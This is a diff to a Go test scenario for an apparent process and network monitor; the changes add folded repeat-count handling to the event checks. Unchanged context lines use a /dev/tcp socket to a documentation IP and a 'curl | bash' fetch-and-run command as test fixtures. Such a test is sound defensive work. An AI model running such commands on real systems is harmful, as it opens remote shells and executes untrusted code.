@@ -14,6 +14,7 @@ import (
 	"os/exec"
 	"path/filepath"
 	"regexp"
+	"strconv"
 	"strings"
 	"sync"
 	"syscall"
@@ -284,6 +285,7 @@ func scenario() error {
 	do("/", "/bin/memory")
 	do("/", "/bin/bash", "-c", "exec 3<>/dev/tcp/203.0.113.50/443")
 	do("/", "/bin/bash", "-c", "/bin/curl one.example:443 | /bin/bash; /bin/true")
+	time.Sleep(6 * time.Second) // flush the last ordinary batch before flooding
 	normal := out.String()
 	fmt.Print(normal)
 
@@ -309,8 +311,8 @@ func scenario() error {
 	if err != nil {
 		return err
 	}
-	if !bytes.Contains(log, []byte("curl connected to one.example on port 443")) || bytes.Contains(log, []byte("ran curl one.example:443")) {
-		return errors.New("save file is missing events or contains command arguments")
+	if !bytes.Contains(log, []byte("curl connected to one.example on port 443 [x")) || bytes.Contains(log, []byte("ann ran curl")) {
+		return errors.New("save file is missing folded connections or contains plain starts")
 	}
 	return check(normal, out.String(), errs.String())
 }
@@ -337,7 +339,7 @@ func isDropped(pid int) error {
 func check(normal, all, errs string) error {
 	var bad []string
 	for want, count := range map[string]int{
-		"  ann ran curl (from init)":                                                  23,
+		"  ann ran curl (from init)":                                                  0,
 		"  curl looked up one.example, got 203.0.113.50":                              21,
 		"  curl connected to one.example on port 443":                                 21,
 		"  curl looked up nope.invalid, no such name":                                 1,
@@ -359,7 +361,7 @@ func check(normal, all, errs string) error {
 		"unknown program": 0,
 		"swapper":         0,
 	} {
-		if got := strings.Count(normal, want); got != count {
+		if got := countEvents(normal, want); got != count {
 			bad = append(bad, fmt.Sprintf("%q: %d times, want %d", want, got, count))
 		}
 	}
@@ -371,6 +373,23 @@ func check(normal, all, errs string) error {
 		return errors.New(strings.Join(bad, "\n  "))
 	}
 	return nil
+}
+
+var folded = regexp.MustCompile(` \[x(\d+)\]$`)
+
+func countEvents(output, want string) int {
+	count := 0
+	for line := range strings.SplitSeq(output, "\n") {
+		if strings.Contains(line, want) {
+			if match := folded.FindStringSubmatch(line); match != nil {
+				n, _ := strconv.Atoi(match[1])
+				count += n
+			} else {
+				count++
+			}
+		}
+	}
+	return count
 }
 
 func copyFile(from, to string) error {
